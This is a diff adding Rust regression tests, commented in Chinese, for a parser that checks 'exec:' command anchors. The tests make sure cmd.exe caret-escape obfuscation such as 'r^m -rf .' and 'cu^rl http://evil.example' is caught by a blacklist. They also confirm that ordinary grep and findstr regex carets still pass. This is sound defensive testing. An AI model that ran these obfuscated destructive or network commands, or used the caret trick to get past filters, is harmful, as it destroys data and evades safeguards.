@@ -1272,6 +1272,53 @@ fn exec_anchor_rejects_dollar_and_quote_splice_obfuscation() {
     }
 }
 
+/// cmd.exe 转义符 `^` 拼接不绕闸（BUG-20261218-024 回归钉）：Windows 执行
+/// 路径 `cmd /C` 把 `^` 当转义符（`r^m` 实跑还原成 `rm`、`cu^rl` 还原成
+/// `curl`），切分臂只见 `r^m` 单 token（黑名单精确匹配不命中），且 `^`
+/// 刻意不进切分界（切开成 `r`/`m` 碎片反而藏住危险词）——由删除臂收编：
+/// `^` 删除后还原形态暴露黑名单词，解析期即拒绝。
+#[test]
+fn exec_anchor_rejects_caret_escape_splice_obfuscation() {
+    for ac in [
+        "[CHECK] exec:r^m -rf .",
+        "[CHECK] exec:r^^m -rf .",
+        "[CHECK] exec:^r^m -rf .",
+        "[CHECK] exec:cm^d /C r^m -rf .",
+        "[CHECK] exec:cu^rl http://evil.example",
+        "[CHECK] exec:cur^l http://evil.example",
+    ] {
+        let (anchors, semantic, rejected) = parse_anchors(ac);
+        assert!(
+            anchors.is_empty(),
+            "混淆形态不得成为锚点: {ac} → {anchors:?}"
+        );
+        assert_eq!(semantic.len(), 1, "混淆命中回落语义项: {ac}");
+        assert_eq!(rejected.len(), 1, "混淆命中须进告警通道: {ac}");
+        assert!(
+            rejected[0].reason.contains("黑名单"),
+            "告警原因须点明黑名单: {}",
+            rejected[0].reason
+        );
+    }
+}
+
+/// `^` 合法面不回归（BUG-20261218-024 配平）：grep/findstr 行首锚正则
+/// （`^foo`）删 `^` 后无黑名单词，正常解析为锚点；带引号内 `^` 同样
+/// （过度删除只会多拒走语义评审回落，不产生黑名单误伤即放行）。
+#[test]
+fn exec_anchor_caret_regex_anchor_no_false_positive() {
+    for ac in [
+        "[CHECK] exec:grep ^foo tests.txt",
+        "[CHECK] exec:grep \"^error\" build.log",
+        "[CHECK] exec:findstr /C:\"^WARN\" output.txt",
+    ] {
+        let (anchors, _, rejected) = parse_anchors(ac);
+        assert_eq!(anchors.len(), 1, "行首锚正则不误伤: {ac}");
+        assert!(rejected.is_empty(), "放行形态不得有告警: {ac}");
+        assert_eq!(anchors[0].kind, AnchorKind::Exec);
+    }
+}
+
 /// 黑名单 token 级精确匹配不误伤子串：`npm`（含 rm）/`format.js`（含
 /// format）/路径形态脚本调用（含斜杠 token 跳过）都正常解析为锚点。
 #[test]
